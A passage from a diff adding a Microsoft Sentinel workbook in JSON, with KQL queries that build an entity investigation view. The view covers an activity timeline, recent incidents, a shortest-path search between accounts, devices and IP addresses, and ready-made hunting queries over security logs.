+                  "linkLabel": "Path to another entity",
+                  "subTarget": "path",
+                  "style": "link"
+                },
+                {
+                  "id": "31ed8e24-58f2-50c8-b0f7-e2b0c502c6e3",
+                  "cellValue": "Tab",
+                  "linkTarget": "parameter",
+                  "linkLabel": "Queries",
+                  "subTarget": "hunt",
+                  "style": "link"
+                }
+              ]
+            },
+            "name": "tabs"
+          },
+          {
+            "type": 12,
+            "content": {
+              "version": "NotebookGroup/1.0",
+              "groupType": "editable",
+              "items": [
+                {
+                  "type": 9,
+                  "content": {
+                    "version": "KqlParameterItem/1.0",
+                    "parameters": [
+                      {
+                        "id": "129a2b98-7801-5578-babe-e7bb6c5b0411",
+                        "version": "KqlParameterItem/1.0",
+                        "name": "Only",
+                        "type": 10,
+                        "label": "Show",
+                        "isRequired": true,
+                        "typeSettings": {
+                          "additionalResourceOptions": [],
+                          "showDefault": false
+                        },
+                        "jsonData": "[{\"value\": \"all\", \"label\": \"All activity\"}, {\"value\": \"new\", \"label\": \"New only\"}]",
+                        "value": "all"
+                      }
+                    ],
+                    "style": "pills",
+                    "queryType": 0,
+                    "resourceType": "microsoft.operationalinsights/workspaces"
+                  },
+                  "name": "story settings"
+                },
+                {
+                  "type": 3,
+                  "content": {
+                    "version": "KqlItem/1.0",
+                    "query": "let Zone = \"{TimeZone}\";\n{Source}\nlet Q = trim(@\"\\s+\", \"{Entity:escapejson}\");\nlet Short = tostring(split(Q, \"@\")[0]);\nlet Start = datetime({TimeRange:startISO});\nlet End = datetime({TimeRange:endISO});\nlet SignIns = (From:datetime, To:datetime) { SigninLogs\n    | where TimeGenerated between (From .. To)\n    | where UserPrincipalName has Q or IPAddress =~ Q or tostring(DeviceDetail.displayName) has Q\n    | project TimeGenerated, Action = strcat(\"Sign-in: \", AppDisplayName), Who = UserPrincipalName, Device = tostring(DeviceDetail.displayName), Address = IPAddress, Object = AppDisplayName, Result = iff(ResultType == \"0\", \"Success\", \"Failure\"), Note = Both(Location, iff(ResultType == \"0\", \"\", strcat(ResultType, \" \", ResultDescription)))\n    | extend Source = \"Sign-ins\" };\nlet Directory = (From:datetime, To:datetime) { AuditLogs\n    | where TimeGenerated between (From .. To)\n    | extend Who = coalesce(tostring(InitiatedBy.user.userPrincipalName), tostring(InitiatedBy.app.displayName)), Address = tostring(InitiatedBy.user.ipAddress), Object = coalesce(tostring(TargetResources[0].userPrincipalName), tostring(TargetResources[0].displayName))\n    | where Who has Q or Address =~ Q or Object has Q\n    | project TimeGenerated, Action = OperationName, Who, Device = \"\", Address, Object, Result = iff(Result =~ \"success\", \"Success\", \"Failure\"), Note = Category\n    | extend Source = \"Entra ID changes\" };\nlet Office = (From:datetime, To:datetime) { OfficeActivity\n    | where TimeGenerated between (From .. To)\n    | where UserId has Q or ClientIP has Q or SourceFileName has Q\n    | project TimeGenerated, Action = Operation, Who = UserId, Device = \"\", Address = ClientIP, Object = coalesce(SourceFileName, OfficeObjectId), Result = \"Success\", Note = iff(Operation has \"InboxRule\", Parameters, OfficeWorkload)\n    | extend Source = \"Microsoft 365 audit\" };\nlet Azure = (From:datetime, To:datetime) { AzureActivity\n    | where TimeGenerated between (From .. To)\n    | where Caller has Q or CallerIpAddress =~ Q or _ResourceId has Q\n    | project TimeGenerated, Action = OperationNameValue, Who = Caller, Device = \"\", Address = CallerIpAddress, Object = _ResourceId, Result = iff(ActivityStatusValue startswith \"Fail\", \"Failure\", \"Success\"), Note = ResourceGroup\n    | extend Source = \"Azure activity\" };\nlet Mail = (From:datetime, To:datetime) { EmailEvents\n    | where TimeGenerated between (From .. To)\n    | where RecipientEmailAddress has Q or SenderFromAddress has Q or SenderFromDomain =~ Q or SenderIPv4 == Q or Subject has Q\n    | project TimeGenerated, Action = strcat(\"Email \", tolower(EmailDirection), \", \", tolower(DeliveryAction)), Who = iff(EmailDirection == \"Outbound\", SenderFromAddress, RecipientEmailAddress), Device = \"\", Address = SenderIPv4, Object = iff(EmailDirection == \"Outbound\", RecipientEmailAddress, SenderFromAddress), Result = iff(DeliveryAction == \"Blocked\", \"Failure\", \"Success\"), Note = Both(Subject, ThreatTypes)\n    | extend Source = \"Email\" };\nlet Clicks = (From:datetime, To:datetime) { UrlClickEvents\n    | where TimeGenerated between (From .. To)\n    | where AccountUpn has Q or IPAddress == Q or Url has Q\n    | project TimeGenerated, Action = case(ActionType == \"ClickAllowed\", \"URL click allowed\", IsClickedThrough, \"URL click through warning\", \"URL click blocked\"), Who = AccountUpn, Device = \"\", Address = IPAddress, Object = Url, Result = iff(ActionType == \"ClickAllowed\" or IsClickedThrough, \"Success\", \"Failure\"), Note = Both(Workload, ThreatTypes)\n    | extend Source = \"URL clicks\" };\nlet Processes = (From:datetime, To:datetime) { DeviceProcessEvents\n    | where TimeGenerated between (From .. To)\n    | where DeviceName has Q or AccountUpn has Q or AccountName =~ Short or FileName =~ Q or SHA256 =~ Q\n    | project TimeGenerated, Action = strcat(\"Process created: \", FileName), Who = coalesce(AccountUpn, AccountName), Device = DeviceName, Address = \"\", Object = FileName, Result = \"Success\", Note = ProcessCommandLine\n    | extend Source = \"Device processes\" };\nlet Network = (From:datetime, To:datetime) { DeviceNetworkEvents\n    | where TimeGenerated between (From .. To)\n    | where DeviceName has Q or RemoteIP == Q or RemoteUrl has Q or InitiatingProcessAccountUpn has Q\n    | project TimeGenerated, Action = strcat(\"Connection: \", InitiatingProcessFileName), Who = InitiatingProcessAccountUpn, Device = DeviceName, Address = RemoteIP, Object = RemoteUrl, Result = iff(ActionType has \"Fail\", \"Failure\", \"Success\"), Note = strcat(\"Port \", RemotePort)\n    | extend Source = \"Device network\" };\nlet Files = (From:datetime, To:datetime) { DeviceFileEvents\n    | where TimeGenerated between (From .. To)\n    | where DeviceName has Q or FileName =~ Q or SHA256 =~ Q or FileOriginUrl has Q or InitiatingProcessAccountName =~ Short\n    | project TimeGenerated, Action = strcat(\"File created: \", InitiatingProcessFileName), Who = coalesce(InitiatingProcessAccountUpn, InitiatingProcessAccountName), Device = DeviceName, Address = \"\", Object = FileName, Result = \"Success\", Note = Both(FolderPath, FileOriginUrl)\n    | extend Source = \"Device files\" };\nlet Logons = (From:datetime, To:datetime) { DeviceLogonEvents\n    | where TimeGenerated between (From .. To)\n    | where DeviceName has Q or AccountName =~ Short or RemoteIP == Q\n    | project TimeGenerated, Action = strcat(\"Logon: \", LogonType), Who = AccountName, Device = DeviceName, Address = RemoteIP, Object = \"\", Result = iff(ActionType == \"LogonSuccess\", \"Success\", \"Failure\"), Note = Both(iff(IsLocalAdmin, \"Local administrator\", \"\"), FailureReason)\n    | extend Source = \"Device logons\" };\nlet Domain = (From:datetime, To:datetime) { union isfuzzy=true\n        (IdentityLogonEvents\n        | where AccountUpn has Q or AccountName =~ Short or DeviceName has Q or TargetDeviceName has Q or IPAddress == Q\n        | project TimeGenerated, Action = strcat(\"Logon: \", Protocol, \", \", LogonType), Who = AccountUpn, Device = DeviceName, Address = IPAddress, Object = TargetDeviceName, Result = iff(ActionType == \"LogonSuccess\", \"Success\", \"Failure\"), Note = FailureReason),\n        (IdentityDirectoryEvents\n        | where AccountUpn has Q or AccountName =~ Short or DeviceName has Q or TargetAccountUpn has Q or IPAddress == Q\n        | project TimeGenerated, Action = ActionType, Who = AccountUpn, Device = DeviceName, Address = IPAddress, Object = coalesce(TargetAccountUpn, TargetDeviceName), Result = \"Success\", Note = tostring(AdditionalFields)),\n        (IdentityQueryEvents\n        | where AccountUpn has Q or AccountName =~ Short or DeviceName has Q or IPAddress == Q\n        | project TimeGenerated, Action = ActionType, Who = AccountUpn, Device = DeviceName, Address = IPAddress, Object = QueryTarget, Result = \"Success\", Note = Query)\n    | where TimeGenerated between (From .. To)\n    | extend Source = \"Active Directory\" };\nlet CloudApps = (From:datetime, To:datetime) { CloudAppEvents\n    | where TimeGenerated between (From .. To)\n    | where AccountDisplayName has Q or AccountId has Q or IPAddress == Q or ObjectName has Q\n    | project TimeGenerated, Action = ActionType, Who = AccountDisplayName, Device = \"\", Address = IPAddress, Object = ObjectName, Result = \"Success\", Note = Application\n    | extend Source = \"Cloud apps\" };\nlet Firewall = (From:datetime, To:datetime) { CommonSecurityLog\n    | where TimeGenerated between (From .. To)\n    | where SourceIP == Q or DestinationIP == Q or SourceUserName has Q or DestinationHostName has Q or DeviceName has Q or RequestURL has Q\n    | project TimeGenerated, Action = strcat(DeviceProduct, \" \", DeviceAction), Who = SourceUserName, Device = coalesce(DeviceName, Computer), Address = iff(SourceIP == Q, DestinationIP, SourceIP), Object = coalesce(DestinationHostName, RequestURL), Result = iff(DeviceAction has_any (\"deny\", \"drop\", \"block\", \"reset\"), \"Failure\", \"Success\"), Note = Activity\n    | extend Source = \"Firewalls and proxies\" };\n\nlet Seen = (From:datetime, To:datetime) { union isfuzzy=true {Tables} };\nlet S = materialize(Seen(Start, End));\n\nlet B = materialize(Seen(Start - 30d, Start));\nlet Origin = dynamic([\"Sign-ins\", \"Entra ID changes\", \"Microsoft 365 audit\", \"Cloud apps\", \"Azure activity\"]);\nlet OldSources = toscalar(B | summarize make_set(Source));\nlet OldPlaces = toscalar(B | where Source in (Origin) | summarize make_set(Address, 10000));\nlet Fresh = array_length(OldSources) == 0;\n\nlet OldDevices = toscalar(B | where isnotempty(Device) | summarize make_set(tolower(Device), 10000));\nlet OldActions = toscalar(B | summarize make_set(strcat(Source, Action), 10000));\nlet OldTargets = toscalar(B | where Source in (\"Device network\", \"Firewalls and proxies\") | summarize make_set(Address, 10000));\nlet Story = S\n| summarize Start = min(TimeGenerated), Times = count(), Things = make_set_if(Object, isnotempty(Object), 3), Note = take_any(Note) by Source, Action, Who, Device, Address, Result, bin(TimeGenerated, 1h)\n| extend Judge = set_has_element(OldSources, Source)\n| extend NewBits = set_difference(pack_array(\n    iff(array_length(OldPlaces) > 0 and Source in (Origin) and isnotempty(Address) and not(set_has_element(OldPlaces, Address)) and not(ipv4_is_private(Address)), \"address\", \"\"),\n    iff(Judge and Source in (\"Device network\", \"Firewalls and proxies\") and isnotempty(Address) and not(set_has_element(OldTargets, Address)), \"destination\", \"\"),\n    iff(Judge and isnotempty(Device) and not(set_has_element(OldDevices, tolower(Device))), \"device\", \"\"),\n    iff(Judge and not(set_has_element(OldActions, strcat(Source, Action))), \"action\", \"\"),\n    iff(Fresh, \"entity\", \"\")), dynamic([\"\"]))\n| project Start, New = strcat_array(NewBits, \", \"), Source, Action = iff(Times > 1, strcat(Action, \" × \", Times), Action), Result, Who, Device, Address, [\"What\"] = strcat_array(Things, \", \"), Note;\nStory\n| where \"{Only}\" == \"all\" or isnotempty(New)\n| order by Start desc\n| take 1000",
+                    "size": 2,
+                    "title": "Timeline, grouped by hour",
+                    "noDataMessage": "No activity in the selected time range.",
+                    "noDataMessageStyle": 4,
+                    "timeContext": {
+                      "durationMs": 7776000000
+                    },
+                    "showExportToExcel": true,
+                    "queryType": 0,
+                    "resourceType": "microsoft.operationalinsights/workspaces",
+                    "crossComponentResources": [
+                      "{Workspace}"
+                    ],
+                    "visualization": "table",
+                    "gridSettings": {
+                      "formatters": [
+                        {
+                          "columnMatch": "Start",
+                          "formatter": 6,
+                          "formatOptions": {
+                            "customColumnWidthSetting": "20ch"
+                          }
+                        },
+                        {
+                          "columnMatch": "New",
+                          "formatter": 18,
+                          "formatOptions": {
+                            "thresholdsOptions": "icons",
+                            "thresholdsGrid": [
+                              {
+                                "operator": "is Empty",
+                                "thresholdValue": "",
+                                "representation": "Blank",
+                                "text": "{0}{1}"
+                              },
+                              {
+                                "operator": "Default",
+                                "thresholdValue": null,
+                                "representation": "Important",
+                                "text": "{0}{1}"
+                              }
+                            ],
+                            "customColumnWidthSetting": "16ch"
+                          }
+                        },
+                        {
+                          "columnMatch": "Source",
+                          "formatter": 1,
+                          "formatOptions": {
+                            "customColumnWidthSetting": "20ch"
+                          }
+                        },
+                        {
+                          "columnMatch": "Action",
+                          "formatter": 1,
+                          "formatOptions": {
+                            "customColumnWidthSetting": "38ch"
+                          }
+                        },
+                        {
+                          "columnMatch": "Result",
+                          "formatter": 18,
+                          "formatOptions": {
+                            "thresholdsOptions": "icons",
+                            "thresholdsGrid": [
+                              {
+                                "operator": "==",
+                                "thresholdValue": "Success",
+                                "representation": "success",
+                                "text": "{0}{1}"
+                              },
+                              {
+                                "operator": "==",
+                                "thresholdValue": "Failure",
+                                "representation": "failed",
+                                "text": "{0}{1}"
+                              },
+                              {
+                                "operator": "Default",
+                                "thresholdValue": null,
+                                "representation": "Blank",
+                                "text": "{0}{1}"
+                              }
+                            ],
+                            "customColumnWidthSetting": "12ch"
+                          }
+                        },
+                        {
+                          "columnMatch": "Who",
+                          "formatter": 1,
+                          "formatOptions": {
+                            "customColumnWidthSetting": "26ch"
+                          }
+                        },
+                        {
+                          "columnMatch": "Device",
+                          "formatter": 1,
+                          "formatOptions": {
+                            "customColumnWidthSetting": "16ch"
+                          }
+                        },
+                        {
+                          "columnMatch": "Address",
+                          "formatter": 1,
+                          "formatOptions": {
+                            "customColumnWidthSetting": "17ch"
+                          }
+                        },
+                        {
+                          "columnMatch": "What",
+                          "formatter": 1,
+                          "formatOptions": {
+                            "customColumnWidthSetting": "34ch"
+                          }
+                        },
+                        {
+                          "columnMatch": "Note",
+                          "formatter": 1
+                        }
+                      ],
+                      "rowLimit": 1000,
+                      "filter": true,
+                      "labelSettings": [
+                        {
+                          "columnId": "Start",
+                          "label": "Time"
+                        },
+                        {
+                          "columnId": "What",
+                          "label": "Object"
+                        }
+                      ]
+                    }
+                  },
+                  "name": "story table"
+                }
+              ]
+            },
+            "name": "story",
+            "conditionalVisibility": {
+              "parameterName": "Tab",
+              "comparison": "isEqualTo",
+              "value": "story"
+            }
+          },
+          {
+            "type": 12,
+            "content": {
+              "version": "NotebookGroup/1.0",
+              "groupType": "editable",
+              "items": [
+                {
+                  "type": 3,
+                  "content": {
+                    "version": "KqlItem/1.0",
+                    "query": "let Zone = \"{TimeZone}\";\n{Source}\nlet Q = trim(@\"\\s+\", \"{Entity:escapejson}\");\nlet Short = tostring(split(Q, \"@\")[0]);\nlet Start = datetime({TimeRange:startISO});\nlet End = datetime({TimeRange:endISO});\n\n\nlet Mentions = materialize(SecurityAlert\n    | where TimeGenerated > ago(90d) and Entities has Short\n    | summarize arg_max(TimeGenerated, *) by SystemAlertId);\nlet Cases = materialize(SecurityIncident\n    | where TimeGenerated > ago(90d)\n    | summarize arg_max(LastModifiedTime, *) by IncidentName\n    | mv-expand Alert = AlertIds to typeof(string)\n    | join kind=inner (Mentions | project SystemAlertId, Tactics, ProductName) on $left.Alert == $right.SystemAlertId\n    | summarize arg_max(LastModifiedTime, *) by IncidentName\n    | extend Verdict = case(Status != \"Closed\", \"Open\", Classification == \"TruePositive\", \"True positive\", Classification == \"BenignPositive\", \"Benign positive\", Classification == \"FalsePositive\", \"False positive\", \"Undetermined\"));\n\nCases\n| project Created = CreatedTime, Incident = strcat(\"#\", IncidentNumber, \"  \", Title), Severity, Verdict, Tactics = replace_regex(Tactics, @\"([a-z])([A-Z])\", @\"\\1 \\2\"), Owner = OwnerOf(Owner), [\"Closing comment\"] = ClassificationComment, Product = ProductName\n| order by Created desc",
+                    "size": 0,
+                    "title": "Incidents, 90 days",
+                    "noDataMessage": "No incidents in the last 90 days.",
+                    "noDataMessageStyle": 3,
+                    "timeContext": {
+                      "durationMs": 7776000000
+                    },
+                    "showExportToExcel": true,
+                    "queryType": 0,
+                    "resourceType": "microsoft.operationalinsights/workspaces",
+                    "crossComponentResources": [
+                      "{Workspace}"
+                    ],
+                    "visualization": "table",
+                    "gridSettings": {
+                      "formatters": [
+                        {
+                          "columnMatch": "Created",
+                          "formatter": 6,
+                          "formatOptions": {
+                            "customColumnWidthSetting": "20ch"
+                          }
+                        },
+                        {
+                          "columnMatch": "Incident",
+                          "formatter": 1,
+                          "formatOptions": {
+                            "customColumnWidthSetting": "44ch"
+                          }
+                        },
+                        {
+                          "columnMatch": "Severity",
+                          "formatter": 18,
+                          "formatOptions": {
+                            "thresholdsOptions": "icons",
+                            "thresholdsGrid": [
+                              {
+                                "operator": "==",
+                                "thresholdValue": "High",
+                                "representation": "Sev0",
+                                "text": "{0}{1}"
+                              },
+                              {
+                                "operator": "==",
+                                "thresholdValue": "Medium",
+                                "representation": "Sev1",
+                                "text": "{0}{1}"
+                              },
+                              {
+                                "operator": "==",
+                                "thresholdValue": "Low",
+                                "representation": "Sev2",
+                                "text": "{0}{1}"
+                              },
+                              {
+                                "operator": "==",
+                                "thresholdValue": "Informational",
+                                "representation": "Sev3",
+                                "text": "{0}{1}"
+                              },
+                              {
+                                "operator": "Default",
+                                "thresholdValue": null,
+                                "representation": "Blank",
+                                "text": "{0}{1}"
+                              }
+                            ],
+                            "customColumnWidthSetting": "13ch"
+                          }
+                        },
+                        {
+                          "columnMatch": "Verdict",
+                          "formatter": 18,
+                          "formatOptions": {
+                            "thresholdsOptions": "icons",
+                            "thresholdsGrid": [
+                              {
+                                "operator": "==",
+                                "thresholdValue": "True positive",
+                                "representation": "4",
+                                "text": "{0}{1}"
+                              },
+                              {
+                                "operator": "==",
+                                "thresholdValue": "Open",
+                                "representation": "pending",
+                                "text": "{0}{1}"
+                              },
+                              {
+                                "operator": "==",
+                                "thresholdValue": "Benign positive",
+                                "representation": "success",
+                                "text": "{0}{1}"
+                              },
+                              {
+                                "operator": "==",
+                                "thresholdValue": "False positive",
+                                "representation": "disabled",
+                                "text": "{0}{1}"
+                              },
+                              {
+                                "operator": "Default",
+                                "thresholdValue": null,
+                                "representation": "unknown",
+                                "text": "{0}{1}"
+                              }
+                            ],
+                            "customColumnWidthSetting": "18ch"
+                          }
+                        },
+                        {
+                          "columnMatch": "Tactics",
+                          "formatter": 1,
+                          "formatOptions": {
+                            "customColumnWidthSetting": "24ch"
+                          }
+                        },
+                        {
+                          "columnMatch": "Owner",
+                          "formatter": 1,
+                          "formatOptions": {
+                            "customColumnWidthSetting": "16ch"
+                          }
+                        },
+                        {
+                          "columnMatch": "Closing comment",
+                          "formatter": 1,
+                          "formatOptions": {
+                            "customColumnWidthSetting": "44ch"
+                          }
+                        },
+                        {
+                          "columnMatch": "Product",
+                          "formatter": 1
+                        }
+                      ],
+                      "rowLimit": 250,
+                      "filter": true,
+                      "labelSettings": [
+                        {
+                          "columnId": "Verdict",
+                          "label": "Classification"
+                        }
+                      ]
+                    }
+                  },
+                  "name": "incidents table"
+                }
+              ]
+            },
+            "name": "incidents",
+            "conditionalVisibility": {
+              "parameterName": "Tab",
+              "comparison": "isEqualTo",
+              "value": "incidents"
+            }
+          },
+          {
+            "type": 12,
+            "content": {
+              "version": "NotebookGroup/1.0",
+              "groupType": "editable",
+              "items": [
+                {
+                  "type": 9,
+                  "content": {
+                    "version": "KqlParameterItem/1.0",
+                    "parameters": [
+                      {
+                        "id": "05cf38fa-e9e1-55ca-a80c-3269d071d55c",
+                        "version": "KqlParameterItem/1.0",
+                        "name": "Other",
+                        "type": 1,
+                        "label": "Target entity",
+                        "description": "Account, device or IP address. Full name.",
+                        "value": ""
+                      }
+                    ],
+                    "style": "pills",
+                    "queryType": 0,
+                    "resourceType": "microsoft.operationalinsights/workspaces"
+                  },
+                  "name": "path search"
+                },
+                {
+                  "type": 3,
+                  "content": {
+                    "version": "KqlItem/1.0",
+                    "query": "let Zone = \"{TimeZone}\";\n{Source}\nlet Q = trim(@\"\\s+\", \"{Entity:escapejson}\");\nlet Short = tostring(split(Q, \"@\")[0]);\nlet Start = datetime({TimeRange:startISO});\nlet End = datetime({TimeRange:endISO});\n\n\nlet Other = tolower(trim(@\"\\s+\", \"{Other:escapejson}\"));\nlet Plain = (s:string) { tolower(tostring(split(s, \"@\")[0])) };\nlet Edges = materialize(union isfuzzy=true\n    (SigninLogs | where TimeGenerated between (Start .. End) and ResultType == \"0\" | project A = Plain(UserPrincipalName), B = IPAddress, How = \"signed in from\"),\n    (SigninLogs | where TimeGenerated between (Start .. End) and ResultType != \"0\" | project A = Plain(UserPrincipalName), B = IPAddress, How = \"was tried from\"),\n    (DeviceLogonEvents | where TimeGenerated between (Start .. End) and ActionType == \"LogonSuccess\" | project A = tolower(AccountName), B = tolower(DeviceName), How = \"signed in to\"),\n    (DeviceNetworkEvents | where TimeGenerated between (Start .. End) and RemoteIPType == \"Public\" | project A = tolower(DeviceName), B = RemoteIP, How = \"connected to\"),\n    (OfficeActivity | where TimeGenerated between (Start .. End) | project A = Plain(UserId), B = ClientIP, How = \"worked from\"),\n    (AuditLogs | where TimeGenerated between (Start .. End) | project A = Plain(tostring(InitiatedBy.user.userPrincipalName)), B = Plain(tostring(TargetResources[0].userPrincipalName)), How = \"changed\")\n    | where isnotempty(A) and isnotempty(B) and A != B\n    | summarize Times = count(), How = take_any(How) by A, B);\n// Entities linked to more than 60 others, such as an office IP address, are left out.\nlet Shared = materialize(union (Edges | summarize Links = dcount(A) by Name = B), (Edges | summarize Links = dcount(B) by Name = A) | where Links > 60 and Name !in (tolower(Short), Other) | project Name);\nlet Steps = Edges | where A !in (Shared) and B !in (Shared);\nlet Links = union (Steps | project From = A, To = B, How, Times, Way = \"forward\"), (Steps | project From = B, To = A, How, Times, Way = \"back\");\nlet Found = Links\n    | make-graph From --> To with_node_id = Name\n    | graph-shortest-paths (s)-[p*1..5]->(t) where s.Name == tolower(Short) and t.Name == tostring(split(Other, \"@\")[0]) project Names = array_concat(pack_array(s.Name), map(p, To)), Hows = map(p, How), Ways = map(p, Way), Counts = map(p, Times)\n    | take 1\n    | mv-expand with_itemindex = I How = Hows to typeof(string), Way = Ways to typeof(string), Count = Counts to typeof(long)\n    | project Step = I + 1, From = tostring(iff(Way == \"forward\", Names[I], Names[I + 1])), Relation = How, To = tostring(iff(Way == \"forward\", Names[I + 1], Names[I])), Records = Count\n    | order by Step asc;\nFound",
+                    "size": 1,
+                    "title": "Shortest path from {Entity} to {Other}",
+                    "noDataMessage": "No path within five steps. Entities linked to more than 60 others are excluded.",
+                    "noDataMessageStyle": 4,
+                    "timeContext": {
+                      "durationMs": 7776000000
+                    },
+                    "queryType": 0,
+                    "resourceType": "microsoft.operationalinsights/workspaces",
+                    "crossComponentResources": [
+                      "{Workspace}"
+                    ],
+                    "visualization": "table",
+                    "gridSettings": {
+                      "formatters": [
+                        {
+                          "columnMatch": "Step",
+                          "formatter": 1,
+                          "formatOptions": {
+                            "customColumnWidthSetting": "7ch"
+                          }
+                        },
+                        {
+                          "columnMatch": "From",
+                          "formatter": 1,
+                          "formatOptions": {
+                            "customColumnWidthSetting": "36ch"
+                          }
+                        },
+                        {
+                          "columnMatch": "Relation",
+                          "formatter": 1,
+                          "formatOptions": {
+                            "customColumnWidthSetting": "22ch"
+                          }
+                        },
+                        {
+                          "columnMatch": "To",
+                          "formatter": 1,
+                          "formatOptions": {
+                            "customColumnWidthSetting": "36ch"
+                          }
+                        },
+                        {
+                          "columnMatch": "Records",
+                          "formatter": 1
+                        }
+                      ],
+                      "rowLimit": 250
+                    }
+                  },
+                  "name": "path table",
+                  "conditionalVisibility": {
+                    "parameterName": "Other",
+                    "comparison": "isNotEqualTo",
+                    "value": ""
+                  }
+                }
+              ]
+            },
+            "name": "path",
+            "conditionalVisibility": {
+              "parameterName": "Tab",
+              "comparison": "isEqualTo",
+              "value": "path"
+            }
+          },
+          {
+            "type": 12,
+            "content": {
+              "version": "NotebookGroup/1.0",
+              "groupType": "editable",
+              "items": [
+                {
+                  "type": 3,
+                  "content": {
+                    "version": "KqlItem/1.0",
+                    "query": "let Zone = \"{TimeZone}\";\n{Source}\nlet Q = trim(@\"\\s+\", \"{Entity:escapejson}\");\nprint Text = strcat(\n\"// Records per table.\\nsearch in (SigninLogs, AADNonInteractiveUserSignInLogs, AuditLogs, OfficeActivity, CloudAppEvents, DeviceProcessEvents, DeviceNetworkEvents, DeviceLogonEvents, EmailEvents, CommonSecurityLog) \\\"\", Q, \"\\\"\\n| where TimeGenerated > ago(14d)\\n| summarize Records = count(), First = min(TimeGenerated), Last = max(TimeGenerated) by $table\\n| order by Records desc\\n\\n\",\n\"// Other accounts on the same IP addresses. Addresses with 50 or more accounts are excluded.\\nlet Its = SigninLogs | where TimeGenerated > ago(14d) and UserPrincipalName has \\\"\", Q, \"\\\" and ResultType == \\\"0\\\" | distinct IPAddress;\\nSigninLogs\\n| where TimeGenerated > ago(14d) and IPAddress in (Its)\\n| summarize Accounts = dcount(UserPrincipalName), Names = make_set(UserPrincipalName, 20), Failures = countif(ResultType != \\\"0\\\") by IPAddress\\n| where Accounts < 50\\n| order by Accounts desc\\n\\n\",\n\"// Non-interactive sign-ins.\\nAADNonInteractiveUserSignInLogs\\n| where TimeGenerated > ago(14d) and (UserPrincipalName has \\\"\", Q, \"\\\" or IPAddress == \\\"\", Q, \"\\\")\\n| summarize Sessions = count(), Apps = make_set(AppDisplayName, 10) by IPAddress, Location, ResultType, bin(TimeGenerated, 1d)\\n| order by TimeGenerated desc\")",
+                    "size": 0,
+                    "title": "Queries for Logs or advanced hunting",
+                    "timeContext": {
+                      "durationMs": 86400000
+                    },
+                    "queryType": 0,
+                    "resourceType": "microsoft.operationalinsights/workspaces",
+                    "crossComponentResources": [
+                      "{Workspace}"
+                    ],
+                    "visualization": "card",
+                    "textSettings": {
+                      "style": "editor"
+                    }
+                  },
+                  "name": "hunt text"
+                }
+              ]
+            },
+            "name": "hunt",
+            "conditionalVisibility": {
+              "parameterName": "Tab",
+              "comparison": "isEqualTo",
+              "value": "hunt"
+            }
+          }
+        ]
+      },
+      "name": "entity",
+      "conditionalVisibility": {
+        "parameterName": "Entity",
+        "comparison": "isNotEqualTo",
+        "value": ""
+      }
+    }
+  ],
+  "isLocked": false,
+  "$schema": "https://github.com/Microsoft/Application-Insights-Workbooks/blob/master/schema/workbook.json"
+}
